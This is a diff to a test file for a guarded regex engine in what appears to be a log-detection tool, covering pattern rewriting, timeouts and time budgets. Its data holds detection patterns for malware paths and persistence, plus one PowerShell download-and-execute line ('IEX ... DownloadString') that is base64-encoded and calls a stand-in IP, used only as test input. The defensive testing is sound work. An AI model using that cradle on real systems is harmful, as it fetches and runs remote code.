@@ -7,9 +7,11 @@ import {
   countUnboundedRepeats,
   createGuardedRegex,
   createRegexTimeoutTracker,
+  GUARDED_REGEX_BUDGET_MS,
   GUARDED_REGEX_LENGTH,
   GUARDED_REGEX_MAX_TIMEOUTS,
   GUARDED_REGEX_RETRY_AFTER,
+  GUARDED_SINGLE_REPEAT_BUDGET_MS,
   newRegexStrikes,
   RegexTimeoutError,
 } from "../../src/analysis/guardedRegex.js";
@@ -22,6 +24,13 @@ const PATTERNS = [
   String.raw`.*\\temp\\.*evil\.exe`,
   String.raw`^.*\\temp\\.*\.ps1$`,
   String.raw`\\temp\\.*evil\.exe$`,
+  // leading / trailing .+ (#3903 follow-up: rewritten to one `.`), escaped and lazy forms
+  ".+evil",
+  "evil.+",
+  ".+?evil.+?",
+  String.raw`\.+evil`,
+  String.raw`a\\.+`,
+  String.raw`^.+evil`,
   // tags.yaml shapes
   String.raw`(?:event_?id|eid)\W{0,4}(?:7045|4697)(?!\d)`,
   String.raw`\\currentversion\\run(?:once)?(?:\\|\s|$)`,
@@ -95,6 +104,15 @@ describe("guarded regex: identical answers (#3903)", () => {
     expect(twoRepeats.test(long)).toBe(true);
   });
 
+  it("rewrites a leading/trailing .+ to a single . (same answer, no backtracking)", () => {
+    expect(compileGuardedRegex(".+:assumed-role/aws:.+").source).toBe(".:assumed-role\\/aws:.");
+    expect(compileGuardedRegex(".+?evil").source).toBe(".evil");
+    expect(compileGuardedRegex(String.raw`\.+evil`).source).toBe(String.raw`\.+evil`);
+    expect(compileGuardedRegex(String.raw`a\.+`).source).toBe(String.raw`a\.+`);
+    expect(compileGuardedRegex(String.raw`a\\.+`).source).toBe(String.raw`a\\.`);
+    expect(compileGuardedRegex(".+evil", "g").source).toBe(".+evil");
+  });
+
   it("keeps the leading .* when the flags hold g or y", () => {
     expect(compileGuardedRegex(".*evil", "g").source).toBe(".*evil");
     expect(compileGuardedRegex(".*evil", "y").source).toBe(".*evil");
@@ -142,14 +160,55 @@ describe("guarded regex: time bound (#3903)", () => {
     expect(guarded.test(`c:\\temp\\x evil ${"y".repeat(5_000)}`)).toBe(true);
   });
 
-  it("tracks timeouts per key and reports a key as skipped at the limit", () => {
+  it("strikes a key out after the limit of real timeouts, and counts every ungraded event", () => {
     const tracker = createRegexTimeoutTracker(2);
-    expect(tracker.skipped("r")).toBe(false);
-    tracker.record("r");
-    expect(tracker.skipped("r")).toBe(false);
-    tracker.record("r");
-    expect(tracker.skipped("r")).toBe(true);
-    expect(tracker.skipped("other")).toBe(false);
-    expect(tracker.counts().get("r")).toBe(2);
+    expect(tracker.struckOut("r")).toBe(false);
+    tracker.record("r", false);
+    expect(tracker.struckOut("r")).toBe(false);
+    tracker.record("r", false);
+    expect(tracker.struckOut("r")).toBe(true);
+    expect(tracker.struckOut("other")).toBe(false);
+    // A long event a struck-out rule skipped is counted too: "stopped on N events" is the truth.
+    tracker.record("r", true);
+    tracker.record("r", true);
+    expect(tracker.counts().get("r")).toBe(4);
+  });
+
+  it("skipLong answers a long value as timed out without running, and runs a short one", () => {
+    const guarded = createGuardedRegex("temp.*x.*evil", "");
+    const long = "c:\\temp\\x ".repeat(1_600);
+    const started = performance.now();
+    for (let i = 0; i < 50; i++)
+      expect(() => guarded.test(long, { skipLong: true })).toThrow(RegexTimeoutError);
+    expect(performance.now() - started).toBeLessThan(200);
+    expect(guarded.test("c:\\temp\\x\\evil.exe", { skipLong: true })).toBe(true);
+    expect(guarded.test("c:\\temp\\a", { skipLong: true })).toBe(false);
+  });
+});
+
+describe("guarded regex: single-repeat budget (#3903 follow-up)", () => {
+  it("gives a one-repeat pattern a larger budget than a two-repeat one", () => {
+    expect(GUARDED_SINGLE_REPEAT_BUDGET_MS).toBeGreaterThanOrEqual(3 * GUARDED_REGEX_BUDGET_MS);
+  });
+
+  it("lets the slowest bundled one-repeat shape finish on a 16 KB encoded ScriptBlock", () => {
+    // ~28 ms on an 8-core Linux machine: the lookbehind's `[^\n]*` rescans the one long line.
+    const pattern = String.raw`(?<!host ?application ?=[^\n]*)(?:securitycenter2\b[\s\S]{0,300}?antivirusproduct\b|antivirusproduct\b)`;
+    const b64 = Buffer.from(
+      "IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.7/a');".repeat(250),
+      "utf16le",
+    )
+      .toString("base64")
+      .slice(0, 16_000);
+    const guarded = createGuardedRegex(pattern, "i");
+    expect(guarded.test(`Creating Scriptblock text (1 of 1):\r\n${b64}`)).toBe(false);
+    expect(guarded.test(`${b64} Get-CimInstance AntiVirusProduct`)).toBe(true);
+  });
+
+  it("still times out a pathological one-repeat pattern on a long value", () => {
+    const guarded = createGuardedRegex("a.*b", "");
+    const started = performance.now();
+    expect(() => guarded.test("a".repeat(32_000))).toThrow(RegexTimeoutError);
+    expect(performance.now() - started).toBeLessThan(2_000);
   });
 });
